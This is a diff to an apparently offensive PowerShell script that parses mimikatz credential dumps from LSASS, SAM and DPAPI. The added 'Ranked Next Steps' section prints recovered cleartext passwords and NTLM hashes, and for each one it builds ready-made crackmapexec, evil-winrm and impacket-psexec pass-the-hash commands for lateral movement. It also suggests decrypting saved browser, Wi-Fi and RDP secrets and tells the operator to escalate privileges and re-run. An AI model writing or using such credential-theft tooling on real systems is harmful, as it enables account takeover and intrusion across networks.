@@ -200,11 +200,39 @@ if ($results.dpapi.Count -gt 0) {
     Write-Host (DIM "  No DPAPI master keys recovered from memory.")
 }
 
-Section "Summary"
+Section "Summary - Ranked Next Steps"
 Write-Host "  $totalHits credential item(s) recovered across $Module."
 if ($totalHits -eq 0) {
     Write-Host (DIM "  Raw mimikatz output follows in case parsing missed a non-standard format:")
     Write-Host (DIM ($raw -split "`n" | Select-Object -First 30 | Out-String))
+} else {
+    $clear = $results.lsass | Where-Object Cleartext
+    $ntlmCreds = @($results.lsass | Where-Object NTLM) + @($results.sam | ForEach-Object { [pscustomobject]@{ User=$_.User; Domain=$env:COMPUTERNAME; NTLM=$_.NTLM } })
+    $ntlmCreds = $ntlmCreds | Sort-Object User, Domain, NTLM -Unique
+
+    if ($clear) {
+        Write-Host (RED "  HIGH-VALUE -- cleartext password(s):")
+        foreach ($r in $clear) {
+            Write-Host "    * $($r.Domain)\$($r.User) : $($r.Cleartext)"
+            Write-Host "      $(DIM "-> crackmapexec smb <targets> -u $($r.User) -p '$($r.Cleartext)'")"
+            Write-Host "      $(DIM "-> evil-winrm -i <target> -u $($r.User) -p '$($r.Cleartext)'")"
+        }
+    }
+    if ($ntlmCreds) {
+        Write-Host (YEL "  Pass-the-hash candidates:")
+        foreach ($r in $ntlmCreds) {
+            Write-Host "    * $($r.Domain)\$($r.User) : $($r.NTLM)"
+            Write-Host "      $(DIM "-> crackmapexec smb <targets> -u $($r.User) -H $($r.NTLM)")"
+            Write-Host "      $(DIM "-> impacket-psexec -hashes :$($r.NTLM) $($r.Domain)/$($r.User)@<target>")"
+        }
+    }
+    if ($results.dpapi) {
+        Write-Host (CYN "  DPAPI keys recovered -- decrypt saved app secrets:")
+        Write-Host "    $(DIM 'Chrome/Edge/Wifi/RDP creds decrypt with the matching GUID + master key above.')"
+    }
+    if (-not $clear -and -not $ntlmCreds -and -not $results.dpapi) {
+        Write-Host (DIM "  Nothing directly reusable yet -- try elevating first (SeDebug/local admin) and re-run.")
+    }
 }
 
 if ($Json) {
